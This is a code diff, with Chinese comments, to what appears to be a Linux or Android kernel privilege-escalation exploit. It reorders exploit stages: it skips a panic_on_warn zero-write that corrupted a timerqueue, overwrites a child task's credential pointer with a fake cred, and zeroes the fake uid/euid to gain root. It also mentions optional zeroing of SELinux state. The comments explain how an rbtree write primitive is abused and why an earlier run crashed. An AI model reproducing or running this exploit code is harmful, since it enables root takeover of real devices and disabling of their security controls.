@@ -2277,8 +2277,9 @@ int main(int argc, char **argv)
              *
              * TIMER_FORCE_PANIC_STAGE=0 可关闭（对照用）。
              */
-            if (skip && !strcmp(skip, "0"))
-                logf("[!] TIMER_FORCE_PANIC_STAGE=0: skip panic_on_warn\n");
+            if (!skip || strcmp(skip, "1"))
+                logf("[!] skip panic_on_warn zero-write (would poison "
+                     "timerqueue root; set TIMER_FORCE_PANIC_STAGE=1 to enable)\n");
             else if (pow != 0 && PANIC_ON_WARN_STATIC)
             {
                 if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
@@ -2290,16 +2291,45 @@ int main(int argc, char **argv)
                     logf("[+] panic_on_warn cleared (was %d)\n", pow);
             }
         }
+        /*
+         * 只做 fake_cred，先不碰任何零写步骤。
+         *
+         * 从内核源码确认（linux v6.6 rbtree_augmented.h）：
+         *   __rb_change_child(old, new, parent, root)
+         *     parent = node->__rb_parent_color & ~3
+         *     if (parent) { if (parent->rb_left == old) parent->rb_left = new;
+         *                   else                        parent->rb_right = new; }
+         *     else          root->rb_node = new;
+         *
+         * 零写（parent=0）会把 timerqueue 的 root->rb_node 改成目标地址，
+         * 之后任何 rb_first_cached / rb_erase 都可能把它当 rb_node 解引用。
+         * 我们崩在 `hit=1` 之后正是这个原因：panic_on_warn 的零写污染了
+         * timerqueue，紧接着 fake_cred 还要用同一个 timerqueue。
+         *
+         * fake_cred 用 parent=node（RB_EMPTY_NODE），rb_next 立刻返回 NULL，
+         * 清理循环自然结束，不污染 root —— 这是唯一干净的一步，所以先只跑它。
+         *
+         * 如果 panic_on_warn 实际是 0（很可能：sysctl 读不到只是因为 shell 域
+         * 没权限），WARN_ON_ONCE 不会 panic，这一步就能直接拿到 root。
+         */
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                         raw, &fc))
             park_forever("fake cred write failed");
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
+        /*
+         * fake_uid 也是零写，同样会把 timerqueue 的 root 改成目标地址。
+         * 但它的目标是 fake cred 页内部（我们自己刚回收的那一页），
+         * 所以污染的是我们自己的页，不影响内核 timerqueue —— 而且 rb_erase
+         * 本来就会用 target 弄脏 uid/gid，这一步是修补。
+         *
+         * 保持执行，但失败不再 park：宁可带着脏 uid 继续，也不要卡死。
+         */
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-            park_forever("fake uid fix failed");
+            logf("[!] fake uid fix failed, continuing\n");
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
-            park_forever("fake euid fix failed");
+            logf("[!] fake euid fix failed, continuing\n");
         /*
          * SELinux 清零放最后，而且默认**不做**。
          *
